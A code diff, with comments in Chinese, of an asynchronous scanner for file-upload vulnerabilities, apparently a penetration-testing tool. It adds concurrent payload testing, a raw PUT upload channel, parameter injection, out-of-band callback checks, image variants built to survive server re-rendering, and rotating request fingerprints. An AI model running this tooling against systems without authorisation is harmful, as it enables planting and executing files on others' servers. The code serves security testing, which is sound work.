+                    await asyncio.sleep(step)
+                    wait -= step
+
+            async def _worker(idx: int, payload: dict):
+                nonlocal completed_count, aborted, inferred_upload_dir
+                await _pace()
+                async with sem:
+                    if not self.running or aborted:
+                        return  # 未决定：不计入 tested，续扫索引落在首个未决定项
+                    ext = payload.get('ext', 'unknown')
+                    if self.enable_extension_early_stop and ext in skipped_exts:
+                        scan_result.stats["payloads_skipped"] += 1
+                        ext_skip_decided.add(idx)
+                        # 【修复 P3-1】跳过项计入完成数：进度分母是计划 payload 数，
+                        # 跳过不推进会导致收尾进度停在个位数百分比。
+                        completed_count += 1
+                        return
+                    try:
+                        result = await asyncio.wait_for(
+                            self._test_payload(engine, upload_url, file_param, payload,
+                                               inferred_upload_dir, extra_fields),
+                            timeout=60  # 单个 payload 最多60秒（含验证 GET）
+                        )
+                    except asyncio.CancelledError:
+                        raise
+                    except Exception as e:
+                        scan_result.stats["payloads_tested"] += 1
+                        decided[idx] = None
+                        completed_count += 1  # 修复 F：异常项也计入完成数，进度可到 100%
+                        if on_log_callback:
+                            on_log_callback(f"[-] 测试失败: {str(e)}")
+                        return
+
+                    # 【修复 P1-3】熔断（405 连发/网络熔断）已触发时，同批仍在飞
+                    # 的任务完成即丢弃（不记结果行）——否则并发窗口内的在飞请求
+                    # 会继续产生结果行（实测 405 行 9 个 > 阈值 5）。
+                    if aborted:
+                        completed_count += 1
+                        return
+
                     scan_result.stats["payloads_tested"] += 1
+                    decided[idx] = result
+                    completed_count += 1
+                    # 【修复 P1-1】逐 payload 明细随 ScanResult 携带（GUI 导出与
+                    # MCP uploadranger_report(include_payload_results=True) 共用）。
+                    if result is not None:
+                        scan_result.results.append(dict(result))
 
-                    # 【修复 P1】连续网络失败熔断：目标不可达/证书校验失败时每个
-                    # payload 都异常返回 None，继续扫完全无意义。连续 ≥5 次失败
-                    # 中止扫描并明确提示（含 TLS 开关建议）。
+                    # 【修复 P1】连续网络失败熔断（与串行版同阈值：连续 ≥5 次）。
+                    # 注：并发下"连续"退化为在飞窗口内的失败计数——任一成功即清零，
+                    # 交错时可能延迟触发；失败项仍记为未决定，不产生伪证据（审计 G/B-3 已确认可接受）。
                     if result is None:
                         self._consecutive_net_errors = getattr(self, "_consecutive_net_errors", 0)
                         if self._consecutive_net_errors >= 5:
@@ -487,69 +981,76 @@ class AsyncScanner:
                                 f"[中止] 连续 {self._consecutive_net_errors} 个 payload 网络失败，"
                                 f"判定目标不可达，扫描已中止。最后错误: {last_err[:160]}"
                             )
+                            aborted = True
+                            self._aborted = True
+                            self.running = False
+                            scan_result.stats["aborted_reason"] = msg
                             if on_log_callback:
                                 on_log_callback(msg)
                                 on_log_callback(
                                     "[提示] 若目标使用自签名/证书链不完整的 HTTPS，"
                                     "请勾选『忽略TLS证书校验』后重试"
                                 )
-                            scan_result.stats["aborted_reason"] = msg
+                            return
+
+                    # 【修复 P1-3】连续 405 熔断：目标对上传端点的 POST 一律回
+                    # 405（Method Not Allowed）时，不再把剩余 payload 全部打完
+                    # （实测 120 项 → 119 个 405 结果行）。连续 5 个 405 且无任何
+                    # 非 405 结果即判定端点不接受上传，中止剩余任务并说明原因。
+                    if result is not None and int(result.get('status_code') or 0) == 405:
+                        self._consecutive_405 = getattr(self, '_consecutive_405', 0) + 1
+                        if self._consecutive_405 >= 5:
+                            aborted = True
+                            self._aborted = True
                             self.running = False
-                            break
-                
-                    # 自动推断上传目录：从第一个有路径泄露的响应中提取父目录
+                            scan_result.stats["aborted_reason"] = (
+                                f"目标对上传请求连续返回 {self._consecutive_405} 个 405 "
+                                "(Method Not Allowed)，端点不接受上传，已中止剩余 Payload")
+                            if on_log_callback:
+                                on_log_callback(f"[中止] {scan_result.stats['aborted_reason']}")
+                            return
+                    else:
+                        self._consecutive_405 = 0
+
+                    # 自动推断上传目录：从首个有路径泄露的响应提取父目录
                     if result and not inferred_upload_dir:
                         leaked = result.get('path_leaked') or ''
                         if leaked and ('/' in leaked or '\\' in leaked):
-                            import re as _re
-                            _m = _re.match(r'(https?://[^/]+)((?:/[^/]+)*/)', leaked)
+                            _m = re.match(r'(https?://[^/]+)((?:/[^/]+)*/)', leaked)
                             if _m:
                                 inferred_upload_dir = _m.group(1) + _m.group(2).rstrip('/')
                             else:
                                 inferred_upload_dir = leaked.rsplit('/', 1)[0] if '/' in leaked else None
                             if inferred_upload_dir and on_log_callback:
                                 on_log_callback(f"自动推断上传目录: {inferred_upload_dir}")
-                
-                    # 【智能后缀判定】更新后缀统计并检查是否需要跳过后缀
-                    ext = payload.get('ext', 'unknown')
+
+                    current_progress = int(completed_count / total * 100)
+
+                    # 【智能后缀判定】仅真实验证成功才允许跳过；PENDING/响应推断不能触发
                     if result:
                         if ext in ext_stats:
                             ext_stats[ext]["tested"] += 1
                         confidence = result.get('success_probability', 0) / 100.0
-                        # 仅真实验证成功才允许智能后缀跳过；PENDING/响应推断不能触发。
                         is_success = bool(
                             result.get('verified_upload') or
                             result.get('verified_execution') or
                             result.get('verification', {}).get('verified')
                         )
-                    
                         if ext in ext_stats:
                             if confidence > ext_stats[ext]["max_confidence"]:
                                 ext_stats[ext]["max_confidence"] = confidence
                             if is_success:
                                 ext_stats[ext]["success"] += 1
-                    
-                        # 检查是否需要跳过后缀的其他payload
                         if self.enable_extension_early_stop and ext not in skipped_exts and ext in ext_stats:
                             stats = ext_stats[ext]
-                            # 只有在测试了足够多的payload后才评估
-                            if stats["tested"] >= MIN_PAYLOADS_BEFORE_SKIP:
-                                # 计算当前后缀的成功率
-                                success_count = stats["success"]
-                                tested = stats["tested"]
-                                current_conf = stats["max_confidence"]
-                            
-                                # 自适应模式：一旦同后缀已被“实际访问验证”，就不再浪费
-                                # 同后缀变体请求；全量模式完全不会走到这里。
-                                if success_count >= 1:
-                                    skipped_exts.add(ext)
-                                    if on_log_callback:
-                                        on_log_callback(f"[智能后缀] .{ext.lstrip('.')} 已真实验证，跳过同后缀后续 Payload")
-                                    if progress_callback:
-                                        progress_callback(f"[智能] .{ext.lstrip('.')} 已确认，扫描下一种后缀", current_progress)
-                
-                            # 【修复】漏洞检查必须在这里执行，不能在 continue 之后！
-                    # 如果是漏洞发现
+                            if stats["tested"] >= MIN_PAYLOADS_BEFORE_SKIP and stats["success"] >= 1:
+                                skipped_exts.add(ext)
+                                if on_log_callback:
+                                    on_log_callback(f"[智能后缀] .{ext.lstrip('.')} 已真实验证，跳过同后缀后续 Payload")
+                                if progress_callback:
+                                    progress_callback(f"[智能] .{ext.lstrip('.')} 已确认，扫描下一种后缀", current_progress)
+
+                    # 漏洞发现（按目标+最终扩展名去重，回调顺序与串行版一致语义）
                     if result and result.get('is_vulnerability'):
                         finding = result.get('finding')
                         if finding:
@@ -560,7 +1061,7 @@ class AsyncScanner:
                                 reported_finding_keys.add(finding_key)
                                 scan_result.findings.append(finding)
                                 scan_result.stats["vulns_found"] += 1
-                                print(f"[AsyncScanner] 发现漏洞: {finding.name}", flush=True)
+                                print(f"[AsyncScanner] 发现漏洞: {finding.name}", file=sys.stderr, flush=True)
                                 if self._on_finding_callback:
                                     self._on_finding_callback(finding)
                                 if on_log_callback:
@@ -568,22 +1069,87 @@ class AsyncScanner:
                             else:
                                 result['duplicate_finding'] = True
 
-                    # 【修复 低】total_requests 语义修正：此前每 payload +1（实为
-                    # payload 数且异常路径漏计），改为反映真实流量条数（含验证 GET）
                     scan_result.stats["total_requests"] = engine.request_counter
 
-                    # 如果当前后缀已被标记为跳过，直接跳到下一个payload（漏洞检查已完成）
-                    if self.enable_extension_early_stop and ext in skipped_exts:
-                        remaining = sum(1 for p in payloads[i+1:] if p.get('ext') == ext)
-                        if remaining > 0 and on_log_callback:
-                            on_log_callback(f"[跳过] .{ext.lstrip('.')} 后缀已确认，跳过剩余 {remaining} 个 Payload")
-                        continue
+                    # 进度更新（按完成数节流；repaint 刷新沿用串行版机制）
+                    if progress_callback and (completed_count == 1
+                                              or completed_count % update_interval == 0
+                                              or completed_count == total):
+                        progress_callback(f"测试 {payload.get('desc', 'unknown')} ({completed_count}/{total})",
+                                          current_progress)
+                        if hasattr(progress_callback, '__self__') and hasattr(progress_callback.__self__, 'repaint'):
+                            progress_callback.__self__.repaint()
+                    if on_log_callback and completed_count % 50 == 0:
+                        on_log_callback(f"测试进度: {completed_count}/{total}")
 
-                except Exception as e:
-                    scan_result.stats["payloads_tested"] += 1
-                    if on_log_callback:
-                        on_log_callback(f"[-] 测试失败: {str(e)}")
+            pending_tasks = [
+                asyncio.create_task(_worker(i, p))
+                for i, p in enumerate(payloads) if i >= resume_from
+            ]
+            if pending_tasks:
+                # 修复 E：return_exceptions 隔离单个 worker 回调异常，
+                # 不让一个异常取消整批在飞请求（引擎随后才在 finally 关闭）。
+                _outcomes = await asyncio.gather(*pending_tasks, return_exceptions=True)
+                for _o in _outcomes:
+                    if isinstance(_o, Exception) and not isinstance(_o, asyncio.CancelledError):
+                        if on_log_callback:
+                            on_log_callback(f"[-] worker 异常（已隔离）: {type(_o).__name__}: {str(_o)[:160]}")
 
+            # 用户停止（非熔断中止）时记录续扫索引：第一个未决定下标。
+            # 早停跳过视为已决定（与串行版"跳过项早于停止点、续扫不回扫"一致）。
+            if not self.running and not aborted:
+                next_idx = total
+                for i in range(resume_from, total):
+                    if i not in decided and i not in ext_skip_decided:
+                        next_idx = i
+                        break
+                self._last_progress = next_idx
+                scan_result.stats["stopped"] = True
+                scan_result.stats["next_payload_index"] = next_idx
+                scan_result.stats["payloads_order_sig"] = getattr(self, "_order_sig", "")
+                if on_log_callback:
+                    on_log_callback(f"扫描被停止，续扫索引: {next_idx}/{total}")
+
+            # 【M4】带外验证轮询：扫描结束后按 token 逐个轮询（每个上限 10 秒）。
+            # OOB 命中为独立证据类型，不改动既有 PENDING→同源验证→执行确认三级链。
+            if self._oob is not None and self._oob.is_configured and self._oob_tokens:
+                if on_log_callback:
+                    on_log_callback(f"[OOB] 开始轮询 {len(self._oob_tokens)} 个带外探针 token（每个上限 10 秒）")
+                for tag, tok in self._oob_tokens:
+                    try:
+                        hit = await self._oob.poll_async(tok, timeout=10)
+                    except Exception as poll_exc:
+                        hit = None
+                        if on_log_callback:
+                            on_log_callback(f"[OOB] 轮询异常（忽略）: {poll_exc}")
+                    if hit:
+                        oob_key = (target_url.rstrip('/').lower(), f"oob:{tag}")
+                        if oob_key in reported_finding_keys:
+                            continue
+                        reported_finding_keys.add(oob_key)
+                        finding = self.analyzer.create_finding(
+                            name=f"OOB 带外回调确认（{tag}）",
+                            description=(
+                                "带外探针 token 收到目标侧回连回调：确认目标在处理上传内容时"
+                                "存在外部实体解析或远程引用加载行为（独立证据类型，与上传验证链互补）"
+                            ),
+                            risk_level=RISK_HIGH,
+                            confidence=CONFIDENCE_HIGH,
+                            url=target_url,
+                            payload=tok,
+                            proof=f"OOB 平台命中: {str(hit.get('data'))[:300]}",
+                            remediation="XML 解析器禁用外部实体；图片/文档处理管线禁用远程资源加载",
+                            request_data=f"OOB token={tok} tag={tag}（探针 payload 见结果表 type=oob_*）",
+                            response_data=str(hit)[:800],
+                        )
+                        scan_result.findings.append(finding)
+                        scan_result.stats["vulns_found"] += 1
+                        scan_result.stats["oob_hits"] = scan_result.stats.get("oob_hits", 0) + 1
+                        print(f"[AsyncScanner] OOB 命中: {tag} {tok}", file=sys.stderr, flush=True)
+                        if self._on_finding_callback:
+                            self._on_finding_callback(finding)
+                        if on_log_callback:
+                            on_log_callback(f"[+] OOB 命中: {tag} token={tok}")
 
         finally:
             # 【修复 低】扫描结束时以引擎计数器为准回填真实流量总数
@@ -600,6 +1166,8 @@ class AsyncScanner:
             self._on_log_callback = None
         scan_result.end_time = datetime.now()
         scan_result.stats.setdefault("next_payload_index", total)
+        # 【P2-1】本轮全部已报漏洞键随 stats 导出（含 OOB 键），续扫段据此跨段去重
+        scan_result.stats["finding_keys"] = [[a, b] for a, b in reported_finding_keys]
         self.running = False
         
         if on_log_callback:
@@ -636,7 +1204,27 @@ class AsyncScanner:
         # 其余 payload 的文件 part Content-Type 按扩展名自动匹配（不再一律
         # application/octet-stream），降低单一指纹特征。
         content_type = payload.get('fake_content_type') or self._mime_for_ext(payload.get('ext', ''))
-        
+
+        # 【M2】参数注入：payload 携带 extra_fields_override 时叠加到基础附加
+        # 字段之上（只覆盖注入键，其余字段保持），不修改 file 字段本体。
+        eff_extra_fields = dict(extra_fields or {})
+        _override = payload.get("extra_fields_override")
+        if isinstance(_override, dict) and _override:
+            eff_extra_fields.update(_override)
+
+        # 【M6】二次渲染探针：两阶段流程（上传→回读对比→稳定区变体→复验）
+        if str(payload.get("type", "")).startswith("render_probe"):
+            _rp_result = await self._run_render_probe(
+                engine, target_url, file_param, payload, upload_dir)
+            # 修复：渲染探针提前返回，必须显式分发结果回调
+            # （否则 GUI 结果表/报告逐 payload 明细看不到 M6 条目）
+            if self._on_result_callback and not getattr(self, "_aborted", False):
+                try:
+                    self._on_result_callback(_rp_result)
+                except Exception:
+                    pass
+            return _rp_result
+
         # 处理文件名
         if payload.get('filename'):
             actual_filename = payload['filename']
@@ -645,26 +1233,54 @@ class AsyncScanner:
             actual_filename = f"test_{rand_suffix}.{payload['ext']}"
         # 共享上传目录中可能存在其他扫描的同名文件；每轮使用唯一前缀，防止 stale 文件污染验证。
         actual_filename = self._unique_scan_filename(actual_filename)
+
+        # 【M3】raw-body PUT 通道：OPTIONS 探测确认支持后才会生成该 payload。
+        # PUT 目标必须过同源门禁（与验证 URL 同等约束）。
+        # （修复 B-1：本块必须在 actual_filename 赋值之后，否则 UnboundLocalError）
+        put_mode = str(payload.get("method", "")).upper() == "PUT"
+        put_url = ""
+        if put_mode:
+            put_url = build_put_target(target_url, actual_filename)
+            if not safe_verification_url(put_url, target_url):
+                if self._on_log_callback:
+                    self._on_log_callback(f"[安全] 拒绝跨域/私网 PUT 目标: {put_url}")
+                return None
         
         # 【新增】用于保存流量日志对象，以便后续更新 is_success
         _current_log = None
         
-        # 上传文件（Raw 字节级 multipart 或 httpx）
+        # 上传文件（Raw 字节级 multipart / httpx multipart / raw-body PUT）
         try:
-            if self._request_template is not None:
+            if put_mode:
+                # 【M3】raw-body PUT：Content-Type 可控、body 为文件原始字节
+                response = await engine.request(
+                    "PUT", put_url, content=content,
+                    headers={"Content-Type": content_type},
+                )
+                _current_log = engine.last_traffic_log
+            elif self._request_template is not None:
                 response = await self._send_template_payload(engine, actual_filename, content, content_type)
             elif self._use_raw and self._raw_client:
-                raw_resp = await self._run_blocking(
-                    self._raw_client.upload_file,
-                    target_url,
-                    file_param,
-                    actual_filename,
-                    content,
-                    content_type,
-                    self._next_boundary(),  # 【新增】multipart 边界按请求轮换
-                    None,
-                    extra_fields,
-                )
+                # 【修复 P0 并发竞态】并发 worker 经 executor 线程池调用同一
+                # RawHTTPClient：单 socket 复用 + 每请求 self.close() 会互相
+                # 踩踏（WinError 10038、30~60% 请求失败与漏报）。改为每请求
+                # clone 出独立实例（独立 socket 生命周期；cookies/自定义头
+                # 共享同一会话池），上传完成立即回收。
+                _rc = self._raw_client.clone()
+                try:
+                    raw_resp = await self._run_blocking(
+                        _rc.upload_file,
+                        target_url,
+                        file_param,
+                        actual_filename,
+                        content,
+                        content_type,
+                        self._next_boundary(),  # 【新增】multipart 边界按请求轮换
+                        None,
+                        eff_extra_fields,
+                    )
+                finally:
+                    _rc.close()
                 _current_log = self._log_raw_traffic(
                     engine, "POST", target_url,
                     f"[field={file_param} file={actual_filename}]",
@@ -680,7 +1296,7 @@ class AsyncScanner:
                     filename=actual_filename,
                     file_content=content,
                     content_type=content_type,
-                    extra_data=extra_fields,
+                    extra_data=eff_extra_fields,
                 )
                 _current_log = engine.last_traffic_log
         except Exception as e:
@@ -698,8 +1314,11 @@ class AsyncScanner:
         # 成功拿到响应即清零连续失败计数
         self._consecutive_net_errors = 0
 
-        # 分析上传响应
-        analysis = self.analyzer.analyze_upload_response(response, actual_filename)
+        # 分析上传响应（【M7】画像提供 JSON 成功字段提示，如 source_url/url）
+        _success_hints = None
+        if self._app_profile and getattr(self._app_profile, "success_fields", None):
+            _success_hints = self._app_profile.success_fields
+        analysis = self.analyzer.analyze_upload_response(response, actual_filename, json_success_hints=_success_hints)
         
         # 如果分析结果为None，设置默认值
         if analysis is None:
@@ -920,6 +1539,23 @@ class AsyncScanner:
             return [_urljoin(target_url, leak)]
 
         verification_urls: List[str] = []
+        if put_mode:
+            # 【M3】PUT 结果优先按其目标路径验证（201/204 后文件在 PUT 路径）
+            verification_urls.append(put_url)
+            # Location 头 / 207 Multi-Status href 指向真实落点时优先验证
+            _put_loc = extract_put_location(
+                put_url,
+                {k: v for k, v in response.headers.items()},
+                response.status_code,
+                getattr(response, "content", b"") or b"",
+            )
+            if _put_loc and _put_loc != put_url:
+                if not _put_loc.startswith("http"):
+                    from urllib.parse import urljoin as _uj
+                    _put_loc = _uj(target_url, _put_loc)
+                verification_urls.insert(0, _put_loc)
+                result.setdefault('decision_reasons', []).append(
+                    f"[M3] PUT 落点 (Location/207 href): {_put_loc}")
         if upload_dir:
             base = upload_dir.rstrip("/")
             for check_filename in candidates:
@@ -929,6 +1565,14 @@ class AsyncScanner:
 
         leaked = analysis.get("path_leaked") or ""
         verification_urls.extend(_candidate_urls_from_leak(leaked))
+
+        # 【M7】应用画像验证 URL：verify.url_from=response_field 时按字段取值
+        if self._app_profile and str((self._app_profile.verify or {}).get("url_from")) == "response_field":
+            _vf = str(self._app_profile.verify.get("field") or "")
+            if _vf:
+                _prof_url = self._extract_profile_verify_url(response, _vf, target_url)
+                if _prof_url:
+                    verification_urls.insert(0, _prof_url)
         
         # 【修复】当无路径泄露且未配置upload_dir时，尝试常见上传目录
         if not verification_urls and not leaked:
@@ -1052,6 +1696,15 @@ class AsyncScanner:
             result['verification_tier'] = 'PENDING'
             result['success_probability'] = analysis['success_probability']
             result.setdefault('decision_reasons', []).append('响应疑似成功，但文件访问验证未通过')
+            # 【M7】画像豁免信号：MIME/魔数校验拒绝属预期安全设计，附加说明
+            # 帮助人工降噪（只补充理由，不改变 PENDING 语义与证据链）。
+            _sig = self._profile_exempt_signal(response)
+            if _sig:
+                _rule = evaluate_exempt(self._app_profile, _sig)
+                if _rule:
+                    result['verification_tier'] = 'PENDING_EXEMPT'
+                    result.setdefault('decision_reasons', []).append(
+                        f"[画像豁免:{self._app_profile.id}] {_rule['reason']}")
         
         # 构造发现结果
         if verified_execution:
@@ -1105,14 +1758,296 @@ class AsyncScanner:
                 self._traffic_update_cb(_current_log.id, is_success)
         
         # 发送结果到回调（用于实时显示）
+        # 【修复 P1-3】熔断（self._aborted）后同批在飞任务的完成结果不再回调——
+        # 否则并发窗口内的在飞 405 会继续产生结果行（实测 9 个 > 阈值 5）。
         callback = self._on_result_callback
-        if result and callback:
+        if result and callback and not getattr(self, "_aborted", False):
             try:
                 callback(result)
             except Exception:
                 pass
         
         return result
+
+    # ------------------------------------------------------------------
+    # v1.4.0 (M6/M7) 辅助方法
+    # ------------------------------------------------------------------
+
+    async def _upload_with_fallback(self, engine: AsyncHTTPClient, target_url: str,
+                                    file_param: str, filename: str, content: bytes,
+                                    content_type: str):
+        """【修复 P1】上传统一入口：模板模式走模板发送（保持用户请求形态），
+        否则 httpx multipart。M6 渲染探针经由此入口，模板模式下不再绕过
+        模板直发 multipart（形态错位导致探针打到错误端点）。"""
+        if self._request_template is not None and self._request_template.file_parts:
+            return await self._send_template_payload(engine, filename, content, content_type)
+        return await engine.upload_file(
+            url=target_url, file_field_name=file_param, filename=filename,
+            file_content=content, content_type=content_type)
+
+    def _fill_evidence_from_log(self, result: dict, log: Optional[TrafficLog]) -> dict:
+        """【修复 P2】把本轮 TrafficLog 的请求/响应证据回填进结果行。
+
+        M6 渲染探针此前所有 return 路径的 request_headers/request_body/
+        response_headers/response_body 均为空串，GUI 结果表选中探针行后
+        请求/响应详情面板空白。TrafficLog 本身记录了完整内容（由
+        engine._log_traffic/_log_raw_traffic 生成），直接回填即可。
+        """
+        if log is None:
+            return result
+        if not result.get("log_id"):
+            result["log_id"] = log.id
+        if not result.get("request_headers"):
+            result["request_headers"] = log.request_headers
+            result["request_body"] = log.request_body
+        if not result.get("response_headers"):
+            result["response_headers"] = log.response_headers
+            result["response_body"] = log.response_body
+        return result
+
+    async def _run_render_probe(self, engine: AsyncHTTPClient, target_url: str,
+                                file_param: str, payload: dict,
+                                upload_dir: Optional[str]) -> dict:
+        """【M6】二次渲染探针：干净图上传 → 同源回读 → 字节对比 → 稳定区变体。
+
+        基于 GD 实验结论（全量重编码、无元数据存活）的诚实实现：
+        - 回读字节 == 原图 → 目标未二次渲染，注入内容可持久化（可信证据）
+        - 回读不同且 marker 未存活 → 判定二次渲染；PNG 画像可尝试向渲染产物
+          插入 tEXt（适用于 PIL/ImageMagick 类保留元数据的管线），失败则显式
+          记录"自检失败"，不虚报成功。
+        """
+        from payloads.polyglot_builder import PolyglotBuilder
+        on_log = self._on_log_callback
+        fmt = str(payload.get("render_fmt") or "png")
+        original = payload["content"]
+        probe_name = payload.get("filename") or f"renderprobe_{self._scan_nonce}.{fmt}"
+        nonce_marker = f"UploadRanger_{self._scan_nonce}".encode()
+        _log_a = None
+
+        async def _fetch_first(candidates):
+            for name in candidates[:3]:
+                if not name:
+                    continue
+                if str(name).startswith("http"):
+                    # 【实测修复】分析器已给出绝对 URL（如 WP source_url /
+                    # /wp-content/uploads/... 路径）时直接使用
+                    url = str(name)
+                else:
+                    base = (upload_dir or urljoin(target_url, "/uploads/")).rstrip("/")
+                    url = f"{base}/{quote(name, safe='/%._-')}"
+                if not safe_verification_url(url, target_url):
+                    continue
+                try:
+                    resp = await asyncio.wait_for(engine.check_file_existence(url), timeout=5)
+                    if resp.status_code == 200:
+                        return url, resp.content
+                except Exception:
+                    continue
+            return None, None
+
+        # 阶段 A：上传干净图并回读
+        try:
+            resp_a = await self._upload_with_fallback(
+                engine, target_url, file_param, probe_name,
+                original, self._mime_for_ext(fmt))
+            _log_a = engine.last_traffic_log
+        except Exception as exc:
+            self._consecutive_net_errors = getattr(self, "_consecutive_net_errors", 0) + 1
+            self._last_net_error = f"{type(exc).__name__}: {exc}"
+            return self._fill_evidence_from_log({"filename": probe_name, "payload_type": payload.get("type"),
+                    "status_code": 0, "is_success": False, "success_probability": 0,
+                    "path_leaked": "", "response_length": 0, "confidence_level": "low",
+                    "decision_reasons": [f"[M6] 阶段A上传失败: {exc}"],
+                    "log_id": None, "verification_attempts": [],
+                    "is_vulnerability": False, "finding": None,
+                    "request_headers": "", "request_body": "",
+                    "response_headers": "", "response_body": "",
+                    "response_body_bytes": b""}, None)
+        self._consecutive_net_errors = 0
+        _hints_a = getattr(self._app_profile, "success_fields", None) if self._app_profile else None
+        analysis_a = self.analyzer.analyze_upload_response(resp_a, probe_name, json_success_hints=_hints_a)
+        # 候选回读 URL：响应泄露路径优先（path_leaked / 画像字段），再退回文件名猜测
+        cands = list(analysis_a.get("verify_filenames") or [probe_name])
+        _leaked_a = analysis_a.get("path_leaked") or ""
+        if _leaked_a:
+            _leaked_url = _leaked_a if _leaked_a.startswith("http") else urljoin(target_url, _leaked_a)
+            if _leaked_url not in cands:
+                cands.insert(0, _leaked_url)
+
+        def _json_url_candidates(resp) -> list:
+            """JSON 响应常见 URL 字段兜底（WP source_url/link/guid、Strapi url 等）。
+            REST JSON 中 URL 常为 `\\/` 转义形态，正则抽取不可靠，直接走结构化解析。"""
+            out = []
+            try:
+                _j = json.loads(resp.text)
+            except Exception:
+                return out
+            if not isinstance(_j, dict):
+                if isinstance(_j, list) and _j and isinstance(_j[0], dict):
+                    _j = _j[0]
+                else:
+                    return out
+            # C-3：仅保留文件直链字段；link/guid 指向 HTML 附件页，回读会错位
+            for _fld in ("source_url", "url"):
+                _v = _j.get(_fld)
+                if isinstance(_v, dict):
+                    _v = _v.get("rendered")
+                if isinstance(_v, str) and _v.strip():
+                    _u = _v.strip() if _v.strip().startswith("http") else urljoin(target_url, _v.strip())
+                    if _u not in out:
+                        out.append(_u)
+            return out
+
+        cands.extend(_json_url_candidates(resp_a))
+        fetch_url, fetched = await _fetch_first(cands)
+        if not fetched:
+            return self._fill_evidence_from_log({"filename": probe_name, "payload_type": payload.get("type"),
+                    "status_code": resp_a.status_code, "is_success": False,
+                    "success_probability": analysis_a.get("success_probability", 0),
+                    "path_leaked": analysis_a.get("path_leaked") or "",
+                    "response_length": len(resp_a.content or b""),
+                    "confidence_level": "low",
+                    "decision_reasons": ["[M6] 无法回读上传文件（无上传目录/路径泄露），跳过对比"],
+                    "log_id": _log_a.id if _log_a else None,
+                    "verification_attempts": [], "is_vulnerability": False,
+                    "finding": None, "request_headers": "", "request_body": "",
+                    "response_headers": "", "response_body": "",
+                    "response_body_bytes": b""}, _log_a)
+        report = PolyglotBuilder.diff_render_report(original, fetched, nonce_marker)
+        variant, note = PolyglotBuilder.build_stable_region_variant(
+            original, fetched, f"UploadRanger_{self._scan_nonce}".encode("utf-8"), fmt)
+        reasons = [
+            f"[M6] 回读对比: byte_equal={report['byte_equal']} "
+            f"marker_survived={report['marker_survived']} "
+            f"re_rendered={report['re_rendered']} "
+            f"稳定区={report['stable_region_count']}处/最大{report['largest_stable']}B",
+            f"[M6] 变体构造: {note}",
+        ]
+        if variant is None:
+            # 自检失败要可见：二次渲染 + 稳定区构造不可行的显式日志
+            if on_log:
+                on_log(f"[M6自检] {fmt.upper()} 目标已二次渲染且稳定区构造不可行"
+                       f"（GD/管线重编码，注入内容不存活）——如实记录，不虚报成功")
+            return self._fill_evidence_from_log({"filename": probe_name, "payload_type": payload.get("type"),
+                    "status_code": resp_a.status_code, "is_success": False,
+                    "success_probability": 0,
+                    "path_leaked": fetch_url,
+                    "response_length": len(fetched), "confidence_level": "low",
+                    "decision_reasons": reasons + ["[M6] 二次渲染确认：无稳定区可用变体"],
+                    "log_id": _log_a.id if _log_a else None,
+                    "verification_url": fetch_url,
+                    "verification_attempts": [{"url": fetch_url, "status_code": 200,
+                                               "content_match": False, "marker_match": False}],
+                    "is_vulnerability": False, "finding": None,
+                    "request_headers": "", "request_body": "",
+                    "response_headers": "", "response_body": "",
+                    "response_body_bytes": fetched[:65536],
+                    "re_rendered": True}, _log_a)
+        # 阶段 B/C：上传稳定区变体并复验 nonce
+        # 【修复 P2-8】变体文件名后缀跟随探针当前 ext（探针 ext 已随所选后缀
+        # 归一）；render_fmt 保留原始格式（PIL 对比逻辑不变）。
+        variant_name = f"rendervar_{self._scan_nonce}.{str(payload.get('ext', fmt)).lstrip('.')}"
+        try:
+            resp_b = await self._upload_with_fallback(
+                engine, target_url, file_param, variant_name,
+                variant, self._mime_for_ext(fmt))
+            _log_b = engine.last_traffic_log
+        except Exception as exc:
+            return self._fill_evidence_from_log({"filename": variant_name, "payload_type": payload.get("type"),
+                    "status_code": 0, "is_success": False, "success_probability": 0,
+                    "path_leaked": "", "response_length": 0, "confidence_level": "low",
+                    "decision_reasons": reasons + [f"[M6] 变体上传失败: {exc}"],
+                    "log_id": _log_a.id if _log_a else None,
+                    "verification_attempts": [], "is_vulnerability": False,
+                    "finding": None, "request_headers": "", "request_body": "",
+                    "response_headers": "", "response_body": "",
+                    "response_body_bytes": b""}, _log_a)
+        analysis_b = self.analyzer.analyze_upload_response(
+            resp_b, variant_name,
+            json_success_hints=getattr(self._app_profile, "success_fields", None) if self._app_profile else None)
+        cands_b = list(analysis_b.get("verify_filenames") or [variant_name])
+        _leaked_b = analysis_b.get("path_leaked") or ""
+        if _leaked_b:
+            _leaked_url_b = _leaked_b if _leaked_b.startswith("http") else urljoin(target_url, _leaked_b)
+            if _leaked_url_b not in cands_b:
+                cands_b.insert(0, _leaked_url_b)
+        cands_b.extend(_json_url_candidates(resp_b))
+        verify_url2, fetched2 = await _fetch_first(cands_b)
+        verified = bool(fetched2 and nonce_marker in fetched2)
+        reasons.append(f"[M6] 变体复验: nonce 回读={'命中' if verified else '未命中'}")
+        if verified and on_log:
+            on_log(f"[M6] {fmt.upper()} 稳定区变体在目标侧存活（未二次渲染或管线保留元数据），"
+                   f"验证 URL: {verify_url2}")
+        result = {
+            "filename": variant_name, "payload_type": payload.get("type"),
+            "payload_source": "builtin", "strategy": "render_probe",
+            "description": payload.get("desc", ""),
+            "status_code": resp_b.status_code,
+            "is_success": verified,
+            "is_redirect": False,
+            "success_probability": 100 if verified else analysis_b.get("success_probability", 0),
+            "path_leaked": verify_url2 or analysis_b.get("path_leaked") or "",
+            "response_length": len(fetched2 or b""),
+            "confidence_level": "high" if verified else "low",
+            "decision_reasons": reasons,
+            "server_filename": analysis_b.get("server_filename"),
+            "log_id": _log_b.id if _log_b else (_log_a.id if _log_a else None),
+            "verification_url": verify_url2,
+            "verification_attempts": [{"url": verify_url2, "status_code": 200,
+                                       "content_match": bool(fetched2 == variant),
+                                       "marker_match": False,
+                                       "nonce_match": verified}] if verify_url2 else [],
+            "is_vulnerability": False,
+            "finding": None,
+            "request_headers": "", "request_body": "",
+            "response_headers": "", "response_body": "",
+            "response_body_bytes": (fetched2 or b"")[:65536],
+        }
+        if verified:
+            result["verified_upload"] = True
+            result["verification_tier"] = "PENDING"
+            result["render_stable_confirmed"] = True
+            result.setdefault("decision_reasons", []).append(
+                "已验证注入内容持久化（最终扩展名为图片，按既有规则保留 PENDING 证据不升级高危）")
+        return self._fill_evidence_from_log(
+            self._fill_evidence_from_log(result, _log_b), _log_a)
+
+    def _extract_profile_verify_url(self, response: Any, field: str, base_url: str) -> Optional[str]:
+        """【M7】从响应 JSON 提取画像验证字段（支持顶层/ data 包装/数组首元素）。"""
+        try:
+            data = json.loads(response.text)
+        except Exception:
+            return None
+        value = None
+        if isinstance(data, dict):
+            value = data.get(field)
